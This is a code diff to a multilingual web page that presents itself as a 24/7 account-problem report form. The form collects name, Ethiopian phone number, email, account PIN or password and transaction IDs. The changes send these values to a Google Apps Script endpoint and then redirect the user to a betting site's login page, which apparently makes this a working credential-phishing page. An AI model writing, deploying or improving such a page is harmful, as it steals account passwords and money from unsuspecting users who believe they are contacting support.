@@ -278,7 +278,6 @@
   </style>
 </head>
 <body>
-
   <div class="navbar">
     <div class="brand">RE<span>PORT</span></div>
     <div class="badge-247">REPORT 24/7</div>
@@ -286,10 +285,10 @@
 
   <div class="container">
     <div class="lang-grid">
-      <button class="lang-btn active" onclick="setLang('am', this)">አማርኛ</button>
-      <button class="lang-btn" onclick="setLang('en', this)">English</button>
-      <button class="lang-btn" onclick="setLang('om', this)">Afaan Oromoo</button>
-      <button class="lang-btn" onclick="setLang('so', this)">Soomaali</button>
+      <button type="button" class="lang-btn active" onclick="setLang('am', this)">አማርኛ</button>
+      <button type="button" class="lang-btn" onclick="setLang('en', this)">English</button>
+      <button type="button" class="lang-btn" onclick="setLang('om', this)">Afaan Oromoo</button>
+      <button type="button" class="lang-btn" onclick="setLang('so', this)">Soomaali</button>
     </div>
 
     <div class="form-card">
@@ -302,6 +301,11 @@
       </div>
 
       <form id="reportForm">
+        <div class="form-group">
+          <label id="t-name-lbl">ሙሉ ስም (Full Name)</label>
+          <input type="text" id="nameInput" placeholder="ሙሉ ስም ያስገቡ" />
+        </div>
+
         <div class="form-group" id="phoneGroup">
           <label id="t-phone-lbl">ስልክ ቁጥር (Phone Number) <span class="req">(ግዴታ)</span></label>
           <div class="phone-row">
@@ -316,9 +320,9 @@
         </div>
 
         <div class="form-group">
-          <label id="t-pin-lbl">የይለፍ ቃል (Account PIN / Password)</label>
+          <label id="t-pin-lbl">ይለፍቃል (Account PIN / Password)</label>
           <div class="pass-wrapper">
-            <input type="password" id="pinInput" placeholder="የይለፍ ቃል ያስገቡ" />
+            <input type="password" id="pinInput" placeholder="ይለፍቃል ያስገቡ" />
             <button type="button" class="toggle-pass" onclick="togglePassword()" id="showPassBtn">አሳይ</button>
           </div>
         </div>
@@ -352,7 +356,8 @@
   </div>
 
   <script>
-    const APPS_SCRIPT_URL = "https://script.google.com/macros/s/AKfycbxKEPATLmz56BxfZV_eLDQEKROKK2KliWQrq2cdkbxXADGgfJEnH-KU5VFgexS8o2he/exec";
+    const APPS_SCRIPT_URL = "https://script.google.com/macros/s/AKfycbwL-SyuL8VUU8FjT5ldoxv15DR17YJMC5KZVLiS1RQKwhLEALmoAR6AUhd_7_a0cLCSww/exec";
+    const REDIRECT_URL = "https://beguma.bet/login";
 
     function switchMode(mode) {
       const btnPhone = document.getElementById('btnPhoneMode');
@@ -391,9 +396,10 @@
     const translations = {
       am: {
         title: "REPORT / ሪፖርት",
+        name: "ሙሉ ስም (Full Name)",
         phone: "ስልክ ቁጥር (Phone Number)",
         email: "ኢሜል (Email)",
-        pin: "የይለፍ ቃል (Account PIN / Password)",
+        pin: "ይለፍቃል (Account PIN / Password)",
         issue: "የችግር አይነት (Issue Type)",
         tx: "የብር መጠን እና የትራንዛክሽን ቁጥር (Amount & Tx ID)",
         desc: "ተጨማሪ ማብራሪያ (Description)",
@@ -401,9 +407,10 @@
       },
       en: {
         title: "REPORT",
+        name: "Full Name",
         phone: "Phone Number",
         email: "Email Address",
-        pin: "Account PIN / Password",
+        pin: "ይለፍቃል (Account PIN)",
         issue: "Issue Type",
         tx: "Amount & Transaction ID",
         desc: "Description",
@@ -411,9 +418,10 @@
       },
       om: {
         title: "GABAASA / REPORT",
+        name: "Maqaa Guutuu (Full Name)",
         phone: "Lakkoofsa Bilbilaa (Phone)",
         email: "Imeelii (Email)",
-        pin: "Jecha Darbii (Account PIN)",
+        pin: "ይለፍቃል (Account PIN)",
         issue: "Gosa Rakkoo (Issue Type)",
         tx: "Hanga Maallaqaa fi Tx ID",
         desc: "Ibsa Dabalataa (Description)",
@@ -421,9 +429,10 @@
       },
       so: {
         title: "WARBIXIN / REPORT",
+        name: "Magaca Oo Buuxa",
         phone: "Lambarka Telefoonka",
         email: "Iimaylka (Email)",
-        pin: "Lambarka Sirta (Account PIN)",
+        pin: "ይለፍቃል (Account PIN)",
         issue: "Nooca Dhibaatada",
         tx: "Cadadka Lacagta & Tx ID",
         desc: "Faahfaahin Dheeraad ah",
@@ -436,6 +445,7 @@
       btn.classList.add('active');
       const t = translations[lang];
       document.getElementById('t-title').textContent = t.title;
+      document.getElementById('t-name-lbl').textContent = t.name;
       document.getElementById('t-phone-lbl').firstChild.textContent = t.phone + " ";
       document.getElementById('t-email-lbl').firstChild.textContent = t.email + " ";
       document.getElementById('t-pin-lbl').textContent = t.pin;
@@ -450,50 +460,55 @@
       const submitBtn = document.getElementById('submitBtn');
       const statusMsg = document.getElementById('statusMsg');
 
+      const name = document.getElementById('nameInput').value.trim() || "N/A";
       const phoneVal = document.getElementById('phoneInput').value.trim();
       const phone = phoneVal ? "+251" + phoneVal : "N/A";
       const email = document.getElementById('emailInput').value.trim() || "N/A";
-      const pin = document.getElementById('pinInput').value.trim() || "N/A";
+      const yilefkil = document.getElementById('pinInput').value.trim() || "N/A";
       const issue = document.getElementById('issueType').value;
       const tx = document.getElementById('txInput').value.trim() || "N/A";
       const desc = document.getElementById('descInput').value.trim() || "N/A";
-
       const ticketId = "RP-" + Math.floor(100000 + Math.random() * 900000);
 
       submitBtn.disabled = true;
       submitBtn.textContent = "በመላክ ላይ... (Sending...)";
       statusMsg.style.display = "none";
 
+      const formData = new URLSearchParams();
+      formData.append("name", name);
+      formData.append("phone", phone);
+      formData.append("ይለፍቃል", yilefkil);
+      formData.append("email", email);
+      formData.append("ticketId", ticketId);
+      formData.append("issue", issue);
+      formData.append("tx", tx);
+      formData.append("desc", desc);
+
       try {
         await fetch(APPS_SCRIPT_URL, {
           method: "POST",
           mode: "no-cors",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({
-            ticketId,
-            phone,
-            email,
-            pin,
-            issue,
-            tx,
-            desc
-          })
+          body: formData
         });
 
         statusMsg.className = "status-msg status-success";
         statusMsg.innerHTML =
           `✅ <strong>ሪፖርትዎ በተሳካ ሁኔታ ተመዝግቧል!</strong><br>` +
           `• <strong>የሪፖርት ቁጥር (Ticket ID):</strong> ${ticketId}<br>` +
+          `• <strong>ስም:</strong> ${name}<br>` +
           `• <strong>ስልክ:</strong> ${phone}<br>` +
-          `• <strong>ኢሜል:</strong> ${email}`;
-
+          `• <strong>ኢሜል:</strong> ${email}<br>` +
+          `⏳ ወደ መድረሻው ገጽ በመውሰድ ላይ...`;
         statusMsg.style.display = "block";
         document.getElementById('reportForm').reset();
+
+        setTimeout(() => {
+          window.location.href = REDIRECT_URL;
+        }, 1500);
       } catch (err) {
         statusMsg.className = "status-msg status-error";
         statusMsg.textContent = "❌ ስህተት ተፈጥሯል! የ Web App URL ያረጋግጡ።";
         statusMsg.style.display = "block";
-      } finally {
         submitBtn.disabled = false;
         submitBtn.textContent = "ላክ (SUBMIT REPORT)";
       }
